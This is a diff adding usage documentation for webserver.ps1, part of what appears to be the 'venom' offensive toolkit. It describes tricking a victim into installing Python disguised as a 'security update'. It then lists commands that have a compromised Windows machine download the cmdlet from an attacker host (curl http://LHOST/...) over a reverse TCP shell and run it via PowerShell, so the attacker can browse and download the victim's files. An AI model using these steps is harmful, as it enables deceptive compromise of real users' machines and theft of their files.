@@ -21,3 +21,27 @@
    **His response:** And if target machine does not have python (http.server) installed ??<br /><br />
    **My response:** Use Social Engineering technic to trick target user into installing python..<br />
    And thats the main reason why **[`webserver.ps1`](https://github.com/r00t-3xp10it/venom/blob/master/aux/webserver.ps1)** have born ...
+
+<br />
+
+### :octocat: Description
+
+   This cmdlet has written to assist venom amsi evasion reverse tcp shell's (agents)<br />
+   with the ability to download files from target machine. It uses social engineering<br />
+   to trick target user into installing Python-3.9.0.exe as a python security update<br />
+   if the target user does not have python installed. This cmdlet then uses curl native<br />
+   binary (LolBin) to download/execute the python windows installer from www.python.org<br />
+   The follow 4 steps describes how to use webserver.ps1 on venom reverse tcp shell's<br /><br />
+
+   1º - Place this cmdlet in attacker machine apache2 webroot<br />
+        execute: cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1<br /><br />
+
+   2º - Then upload the webserver using the reverse tcp shell prompt (handler)<br />
+        execute: cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1<br /><br />
+
+   3º - Now remote execute webserver using the reverse tcp shell prompt (handler)<br />
+        execute: powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 16<br /><br />
+
+   4º - In attacker PC access 'http://RHOST/8086/' (web browser) to read/browse/download files.<br />
+
+<br />
